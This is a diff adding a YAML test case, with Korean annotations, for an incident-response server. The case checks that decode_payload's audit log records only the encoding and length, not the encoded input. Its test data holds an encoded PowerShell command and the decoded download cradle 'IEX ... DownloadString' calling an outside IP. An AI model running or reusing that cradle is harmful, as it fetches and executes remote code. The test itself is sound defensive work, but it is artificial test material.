@@ -1,0 +1,55 @@
+# Matrix case P3075-080: decode_payload records {"encoding", "data_length"}
+# (core.py 1002-1004) instead of the encoded data it was given, so the
+# record of a decode does not say what was decoded.
+# The audit log is read back with read_evidence_file, whose allowed roots
+# include cfg.db_dir (artifacts.py 57-65).
+case_id: P3075-080
+problem: P3075
+server: mulder
+variant: mulder-3164843
+commit: 3164843baf74c7fe69e7121dbd6150f8f77ce660
+display: multi-call
+level: mcp
+realism: common
+realism_ko: "PowerShell `-EncodedCommand` 값처럼 로그나 명령줄에서 본 인코딩 문자열을 그대로 넘겨 푸는 것은 `decode_payload`의 기본 사용법이다."
+coverage: full
+summary: >-
+  decode_payload with a PowerShell -EncodedCommand string (utf16le) returns
+  the decoded download cradle, but the audit entry is only
+  {"encoding": "utf16le", "data_length": 184}: the encoded string is not in
+  the record.
+summary_ko: "PowerShell `-EncodedCommand` 문자열을 `utf16le`로 `decode_payload`에 주면 풀린 다운로드 명령이 오는데, 기록 항목은 `{\"encoding\": \"utf16le\", \"data_length\": 184}`뿐이라 푼 문자열이 기록에 없다."
+defect_ko: "이 서버의 `decode_payload`는 입력 문자열 대신 그 길이만 기록한다. 무엇을 풀었는지 알 수 있게 입력(또는 그 해시)을 기록해야 한다. 기록을 읽는 모델과 보고서는 이 해독 결과가 어느 명령줄에서 나왔는지 다시 확인하지 못한다."
+setup_ko: "SSH 로그 한 개가 든 증거 폴더로 사건(`ir-2026-124`)을 만들었다."
+fixture:
+  - path: logs/auth.log
+    text: |
+      Mar  3 09:15:02 web01 sshd[2240]: Accepted password for deploy from 198.51.100.23 port 51460 ssh2
+steps:
+  - tool: scan_evidence
+    note_ko: "준비: 사건 만들기"
+    args:
+      evidence_path: ${EVIDENCE}
+      case_id: ir-2026-124
+  - tool: decode_payload
+    note_ko: "결함 호출: PowerShell 인코딩 명령 풀기"
+    args:
+      data: SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA3AC8AYQAnACkA
+      encoding: utf16le
+  - tool: read_evidence_file
+    note_ko: "기록을 다시 읽는다"
+    args:
+      file_path: ${DB_DIR}/ir-2026-124.audit.jsonl
+expect:
+  - step: 2
+    note_ko: "풀린 명령이 응답에 있다"
+    contains: "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.7/a')"
+  - step: 3
+    note_ko: "기록 항목은 인코딩 이름과 길이뿐이다"
+    contains: '\"tool_name\":\"decode_payload\",\"params\":{\"encoding\":\"utf16le\",\"data_length\":184}'
+  - step: 3
+    note_ko: "기록에 입력 문자열이 없다"
+    not_contains: 'SQBFAFgAIAAoAE4AZQB3'
+  - file_not_contains: ${DB_DIR}/ir-2026-124.audit.jsonl
+    note_ko: "마지막 호출 뒤에도 기록 파일에 입력 문자열이 없다"
+    text: 'SQBFAFgAIAAoAE4AZQB3'
